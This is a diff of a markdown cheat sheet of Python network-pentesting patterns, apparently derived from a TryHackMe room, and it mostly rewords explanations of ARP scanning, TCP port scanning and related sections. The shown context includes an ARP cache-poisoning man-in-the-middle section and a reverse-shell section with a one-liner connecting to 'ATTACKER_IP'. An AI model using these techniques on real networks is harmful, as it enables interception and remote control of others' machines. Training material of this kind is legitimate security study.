@@ -10,25 +10,30 @@ Python patterns for network discovery, scanning, and manipulation at Layer 2–4
 
 ## ARP Scanning with `scapy`
 
-Discover live hosts on a local subnet — more reliable than ICMP because a host has to answer ARP to talk IPv4 on the segment, whatever its firewall drops:
+ARP scanning discovers live hosts on the local subnet. A host has to answer ARP requests to communicate over IPv4 on the segment, even if its firewall drops ICMP, so an ARP scan is more reliable than a ping sweep:
 
 ```python
 from scapy.all import *
 
-def arp_scan(ip_range, iface="eth0"):
-    packet = Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip_range)
-    answered, _ = srp(packet, timeout=2, iface=iface, inter=0.1, verbose=False)
-    return [(rcv[ARP].psrc, rcv[Ether].src) for snd, rcv in answered]
+def arp_scan(network, iface="eth0"):
+    request = Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=network)
+    answered, _ = srp(request, iface=iface, timeout=2, retry=1, verbose=False)
+    return {reply.psrc: reply.hwsrc for _, reply in answered}
+
+for ip, mac in arp_scan("192.0.2.0/24").items():
+    print(ip, mac)
 ```
 
-- `srp()` sends/receives at Layer 2 (use `sr()` for Layer 3)
-- `Ether(dst="ff:ff:ff:ff:ff:ff")` = broadcast to all devices
-- `ARP(pdst=...)` accepts single IPs or CIDR ranges (`192.0.2.0/24`)
-- Requires `sudo` — raw packet crafting needs root
+- `Ether(dst="ff:ff:ff:ff:ff:ff")` sends the request to the broadcast address, because the MAC address of the target isn't known yet
+- `ARP(pdst=...)` accepts a single address or a CIDR range
+- `srp()` sends and receives at layer 2. `sr()` works at layer 3
+- `retry=1` repeats the request once for hosts that didn't answer. Add `inter=0.1` to slow the scan down
+- The script needs root for raw sockets
+- ARP isn't routed, so the scan covers only the local network segment
 
 ## TCP Port Scanning with `socket`
 
-Connect scan — Python's `socket` handles the full TCP three-way handshake:
+This is a connect scan, like Nmap's `-sT`. The operating system performs the full TCP handshake for each port:
 
 ```python
 import socket
@@ -44,9 +49,9 @@ def port_scan(ip, ports, timeout=0.5):
     return open_ports
 ```
 
-- `connect_ex()` returns an error number where `connect()` raises an exception, so a loop over ports needs no `try`
-- `AF_INET` = IPv4, `SOCK_STREAM` = TCP
-- `gethostbyname(hostname)` resolves DNS before scanning
+- `connect_ex()` returns an error number, while `connect()` raises an exception. A loop over many ports therefore needs no `try` block
+- `AF_INET` selects IPv4 (`AF_INET6` for IPv6), and `SOCK_STREAM` selects TCP
+- Resolve a host name once with `socket.gethostbyname()` before the loop, to avoid a DNS lookup for every port
 
 ### Reading the Return Code
 
@@ -102,7 +107,7 @@ def port_scan(ip, ports, workers=50):
 
 ## ARP Spoofing with `scapy`
 
-MITM via ARP cache poisoning — tell the victim you're the gateway and vice versa:
+Man-in-the-middle through ARP cache poisoning. The victim is told that the gateway has your MAC address, and the gateway is told the same about the victim:
 
 ```python
 from scapy.all import *
@@ -188,7 +193,7 @@ sniff(iface="eth0", store=False, prn=sniff_callback)
 
 ## Reverse Shell (Python)
 
-Minimal TCP reverse shell — connects back to attacker:
+A minimal TCP reverse shell that connects back to the attacker:
 
 ```python
 import socket, subprocess, os
@@ -229,3 +234,4 @@ python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect(("ATTACKER_I
 - [Scapy documentation: usage](https://scapy.readthedocs.io/en/latest/usage.html)
 - [Python documentation: socket](https://docs.python.org/3/library/socket.html)
 - [NetfilterQueue: README](https://github.com/oremanj/python-netfilterqueue)
+- Based on: TryHackMe, [*Python: Pentesting Scripts*](https://tryhackme.com/room/pythonpentestingscripts)
